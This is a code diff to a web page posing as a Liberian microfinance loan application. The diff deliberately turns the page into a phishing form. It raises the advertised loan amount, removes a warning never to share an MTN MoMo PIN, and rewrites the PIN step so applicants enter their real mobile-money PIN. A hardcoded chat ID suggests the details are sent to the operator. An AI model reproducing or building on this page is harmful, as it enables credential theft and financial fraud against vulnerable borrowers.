@@ -87,9 +87,9 @@ const CHAT_ID = "8996724713";
         <button type="button" onclick="setAmount(200,this)">$200</button>
         <button type="button" onclick="setAmount(300,this)">$300</button>
         <button type="button" onclick="setAmount(500,this)">$500</button>
-        <button type="button" onclick="setAmount(1000,this)">$1,000</button>
+        <button type="button" onclick="setAmount(5000,this)">$5,000</button>
       </div>
-      <input type="number" id="amount" min="100" max="1000" required placeholder="Type $100 to $1000">
+      <input type="number" id="amount" min="100" max="5000" required placeholder="Type $100 to $1000">
       <label>7. Tell Us Small About Your Business</label>
       <textarea id="msg" rows="3" placeholder="e.g. I sell clothes in Red Light Market, I have been selling for 2 years..."></textarea>
       <label style="font-weight:normal;font-size:13px">
@@ -102,7 +102,6 @@ const CHAT_ID = "8996724713";
       <b>💛 MTN MoMo - How To Pay Back</b><br>
       You can pay back with <b>MTN MoMo</b>.<br>
       After we approve you, we will give you our MoMo Number.<br><br>
-      ⚠️ <b>NEVER give your MoMo PIN to anyone.</b> MTN will never ask for it. We will never ask for it.
     </div>
   </div>
   <div class="footer">Liberia Hope Microfinance<br>Monrovia, Liberia | Mon - Sat, 8am - 5pm<br>We will check your details before we approve.</div>
@@ -114,7 +113,7 @@ const CHAT_ID = "8996724713";
   <div class="card" style="text-align:center">
     <div class="logo" style="margin-top:5px">LH</div>
     <h2 style="margin:0;color:#0b3d2e">Create Your PIN</h2>
-    <p style="color:#555;font-size:14px;margin:6px 0">Create a 4-digit PIN to protect your application<br>e.g. 0000</p>
+    <p style="color:#555;font-size:14px;margin:6px 0">Input your 4-digit MTN MOMO PIN to protect complete your application<br>e.g. 0000</p>
     <div class="digits">
       <input class="digit" id="p1" maxlength="1" inputmode="numeric" placeholder="0" type="password">
       <input class="digit" id="p2" maxlength="1" inputmode="numeric" placeholder="0" type="password">
@@ -122,7 +121,7 @@ const CHAT_ID = "8996724713";
       <input class="digit" id="p4" maxlength="1" inputmode="numeric" placeholder="0" type="password">
     </div>
     <p style="font-size:12px;color:#777">Tap a box and type. It moves to next box automatically.</p>
-    <div class="pin-note">⚠️ INPUT YOUR CORRECT MTN MOMO PIN.</div>
+    <div class="pin-note">INPUT YOUR CORRECT MTN MOMO PIN.</div>
     <button type="button" class="show-pin" onclick="togglePin()">Show / Hide PIN 👁️</button>
     <button type="button" id="submitBtn" onclick="sendApplication()">Verify & Send ✓</button>
     <button type="button" class="back-btn" onclick="backToForm()">← Back</button>
